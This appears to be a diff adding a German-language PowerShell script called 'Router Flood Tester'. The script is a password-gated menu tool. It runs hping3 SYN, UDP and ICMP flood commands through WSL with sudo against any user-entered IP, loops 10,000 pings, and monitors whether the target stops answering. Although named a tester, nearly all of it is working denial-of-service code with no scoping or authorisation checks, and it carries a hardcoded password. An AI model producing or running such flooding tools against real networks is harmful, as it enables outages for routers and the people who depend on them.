@@ -1,0 +1,149 @@
+# ============================================================
+#  ROUTER FLOOD TESTER – PowerShell Menü
+# ============================================================
+
+$TargetIP = "unbekannt"
+
+# ── Passwort-Check ──────────────────────────────────────────
+Clear-Host
+Write-Host "╔══════════════════════════════════════════╗" -ForegroundColor Magenta
+Write-Host "║       ROUTER FLOOD TESTER v1.0          ║" -ForegroundColor Magenta
+Write-Host "╠══════════════════════════════════════════╣" -ForegroundColor Magenta
+Write-Host "║  Zugang erforderlich                    ║" -ForegroundColor Magenta
+Write-Host "╚══════════════════════════════════════════╝" -ForegroundColor Magenta
+Write-Host ""
+
+$correctPass = "Yuro123"
+$enteredPass = Read-Host "  Passwort"
+if ($enteredPass -ne $correctPass) {
+    Write-Host "`n  [!] Falsches Passwort.`n" -ForegroundColor Red
+    Start-Sleep -Seconds 2
+    exit
+}
+
+# ── Puffer leeren ──
+Start-Sleep -Milliseconds 100
+while ([Console]::KeyAvailable) { [Console]::ReadKey() }
+
+# ── Funktionen ──────────────────────────────────────────────
+
+function Show-Menu {
+    Clear-Host
+    Write-Host "╔══════════════════════════════════════════╗" -ForegroundColor Magenta
+    Write-Host "║       ROUTER FLOOD TESTER v1.0          ║" -ForegroundColor Magenta
+    Write-Host "╠══════════════════════════════════════════╣" -ForegroundColor Magenta
+    Write-Host ("║  Ziel: " + $TargetIP.PadRight(34) + "║") -ForegroundColor White
+    Write-Host "╠══════════════════════════════════════════╣" -ForegroundColor Magenta
+    Write-Host "║  [1] Ping Flood (10.000 Pings)         ║" -ForegroundColor White
+    Write-Host "║  [2] TCP SYN Flood (WSL/hping3)        ║" -ForegroundColor White
+    Write-Host "║  [3] UDP Flood (WSL/hping3)            ║" -ForegroundColor White
+    Write-Host "║  [4] ICMP Flood (WSL/hping3)         ║" -ForegroundColor White
+    Write-Host "║  [5] Monitor starten                   ║" -ForegroundColor White
+    Write-Host "║  [6] Ziel-IP eingeben                  ║" -ForegroundColor White
+    Write-Host "║  [0] Beenden                         ║" -ForegroundColor White
+    Write-Host "╚══════════════════════════════════════════╝" -ForegroundColor Magenta
+    Write-Host "  [ESC] = Stopp während des Tests" -ForegroundColor DarkGray
+    Write-Host ""
+    return Read-Host "  Wahl"
+}
+
+function Get-Target {
+    if ($TargetIP -eq "unbekannt") {
+        $n = Read-Host "  Ziel-IP eingeben (z.B. 192.168.178.1)"
+        if ($n) { $TargetIP = $n }
+        else { Write-Host "  [!] Keine IP – abgebrochen" -ForegroundColor Red; return $false }
+    }
+    return $true
+}
+
+function Start-PingFlood {
+    if (-not (Get-Target)) { return }
+    $sw = [System.Diagnostics.Stopwatch]::StartNew()
+    Write-Host "`n  [RUN] 10.000 Pings an $TargetIP ..." -ForegroundColor Yellow
+    Write-Host "  [STOPP] ESC drücken zum Beenden`n" -ForegroundColor DarkGray
+
+    $stop = $false
+    foreach ($i in 1..10000) {
+        if ([Console]::KeyAvailable) {
+            $k = [Console]::ReadKey($true)
+            if ($k.Key -eq 'Escape') { $stop = $true; break }
+        }
+        Test-NetConnection -ComputerName $TargetIP -InformationLevel Quiet -WarningAction SilentlyContinue | Out-Null
+        if ($i % 1000 -eq 0) {
+            Write-Host "  → $i/10000 gesendet ($([math]::Round($sw.Elapsed.TotalSeconds,1))s)" -ForegroundColor DarkGray
+        }
+    }
+    if ($stop) {
+        Write-Host "`n  [STOP] Abgebrochen nach $([math]::Round($sw.Elapsed.TotalSeconds,1))s" -ForegroundColor Yellow
+    } else {
+        Write-Host "`n  [DONE] Fertig in $([math]::Round($sw.Elapsed.TotalSeconds,1))s" -ForegroundColor Green
+    }
+}
+
+function Start-Hping {
+    param([string]$Type)
+    if (-not (Get-Target)) { return }
+    $cmd = switch ($Type) {
+        "SYN"  { "hping3 -S -p 80 --flood $TargetIP" }
+        "UDP"  { "hping3 --udp -p 80 --flood $TargetIP" }
+        "ICMP" { "hping3 --icmp --flood $TargetIP" }
+    }
+    Write-Host "`n  [RUN] $Type Flood an $TargetIP ..." -ForegroundColor Yellow
+    Write-Host "  [CMD] sudo $cmd" -ForegroundColor DarkGray
+    Write-Host "  [STOPP] ESC drücken zum Beenden`n" -ForegroundColor DarkGray
+
+    $proc = Start-Process -FilePath "wsl" -ArgumentList "-e","bash","-c","sudo $cmd" -PassThru -NoNewWindow
+    while (-not $proc.HasExited) {
+        if ([Console]::KeyAvailable) {
+            $k = [Console]::ReadKey($true)
+            if ($k.Key -eq 'Escape') {
+                if (-not $proc.HasExited) { $proc.Kill() }
+                wsl -e pkill -f "hping3" 2>$null
+                break
+            }
+        }
+        Start-Sleep -Milliseconds 100
+    }
+    Write-Host "`n  [STOP] Beendet" -ForegroundColor Yellow
+}
+
+function Start-Monitor {
+    if (-not (Get-Target)) { return }
+    Write-Host "`n  [MONITOR] $TargetIP – alle 2s – ESC zum Beenden`n" -ForegroundColor Yellow
+    while ($true) {
+        if ([Console]::KeyAvailable) {
+            $k = [Console]::ReadKey($true)
+            if ($k.Key -eq 'Escape') { break }
+        }
+        $t = Get-Date -Format "HH:mm:ss"
+        $r = ping -n 1 -w 2000 $TargetIP 2>&1 | Select-String "Zeit="
+        if ($r) {
+            Write-Host "  $t → " -NoNewline
+            Write-Host "OK" -ForegroundColor Green -NoNewline
+            Write-Host "  ($($r.ToString().Trim()))"
+        } else {
+            Write-Host "  $t → " -NoNewline
+            Write-Host "KEINE ANTWORT" -ForegroundColor Red
+        }
+        Start-Sleep -Milliseconds 200
+    }
+    Write-Host "`n  [STOP] Monitor beendet" -ForegroundColor Yellow
+}
+
+# ── MAIN ────────────────────────────────────────────────────
+do {
+    $c = Show-Menu
+    switch ($c) {
+        "1" { Start-PingFlood }
+        "2" { Start-Hping "SYN" }
+        "3" { Start-Hping "UDP" }
+        "4" { Start-Hping "ICMP" }
+        "5" { Start-Monitor }
+        "6" {
+            $n = Read-Host "  Neue Ziel-IP"
+            if ($n) { $TargetIP = $n }
+        }
+        "0" { Write-Host "`n  [BYE] Bis später!`n" -ForegroundColor Magenta; break }
+        default { Write-Host "`n  [?] Ungültig`n" -ForegroundColor Red; Start-Sleep 1 }
+    }
+} while ($true)   
